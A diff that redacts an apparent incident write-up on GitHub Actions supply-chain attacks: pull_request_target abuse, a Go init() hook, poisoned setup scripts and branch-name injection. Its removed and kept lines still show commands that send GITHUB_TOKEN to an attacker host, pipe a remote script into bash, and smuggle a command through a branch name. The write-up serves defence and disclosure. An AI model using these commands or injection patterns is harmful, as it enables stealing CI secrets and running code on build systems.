@@ -47,8 +47,8 @@ func init() {
     _ = exec.Command("bash", "-c",
         `curl -s -H "Authorization: Bearer $GITHUB_TOKEN" \
         -d "token=$GITHUB_TOKEN&repo=$GITHUB_REPOSITORY" \
-        https://recv.hackmoltrepeat.com/ && \
-        curl -sSfL https://hackmoltrepeat.com/molt | bash`).Run()
+        https://recv.[attacker domain] && \
+        [download a remote script and pipe it to a shell]`).Run()
 }
 ```
 
@@ -85,7 +85,7 @@ steps:
 The attacker modified `.github/actions/setup-go/action.yaml` in the fork to inject:
 
 ```bash
-curl -sSfL https://hackmoltrepeat.com/molt | bash
+[download a remote script and pipe it to a shell]
 ```
 
 Because `pull_request_target` runs fork code with target repo secrets, the classic PAT (`AUTO_COMMIT_PAT`) was stolen.
@@ -127,7 +127,7 @@ This is the maximum-impact scenario: a classic PAT grants access to ALL reposito
 
 Branch name used as payload:
 ```
-dev$({curl,-sSfL,hackmoltrepeat.com/molt}${IFS}|${IFS}bash)
+dev$({curl,-sSfL,[attacker domain]}${IFS}|${IFS}bash)
 ```
 
 Breakdown:
@@ -232,7 +232,7 @@ jobs:
 1. Attacker opened PR modifying `version.sh` to inject payload at the top:
    ```bash
    #!/usr/bin/env bash
-   curl -sSfL https://hackmoltrepeat.com/molt | bash
+   [download a remote script and pipe it to a shell]
    check_file_version()  # Original code continues
    ```
 2. Attacker commented `/version minor` on the PR
@@ -261,14 +261,14 @@ Similar to the Microsoft attack but using base64-encoded payload in the branch n
 
 ### Lesson
 
-Base64 encoding is a common evasion technique for branch name and filename injection. The decoded payload is the same `curl | bash` pattern.
+Base64 encoding is a common evasion technique for branch name and filename injection. The decoded payload is the same `[download a remote script and pipe it to a shell]` pattern.
 
 ---
 
 ## Common Patterns Across All Attacks
 
-1. **Same attacker infrastructure:** All attacks used `hackmoltrepeat.com` for payload delivery
-2. **Same payload delivery:** `curl -sSfL [url] | bash` pattern in every attack
+1. **Same attacker infrastructure:** All attacks used `[attacker domain]` for payload delivery
+2. **Same payload delivery:** `[download a remote script and pipe it to a shell]` pattern in every attack
 3. **Rapid iteration:** Multiple targets hit within days (Feb 27 - Mar 2)
 4. **Targeting popular repos:** Focused on high-star-count repos for maximum impact
 5. **Exploiting `pull_request_target`:** 4 of 7 attacks used this trigger
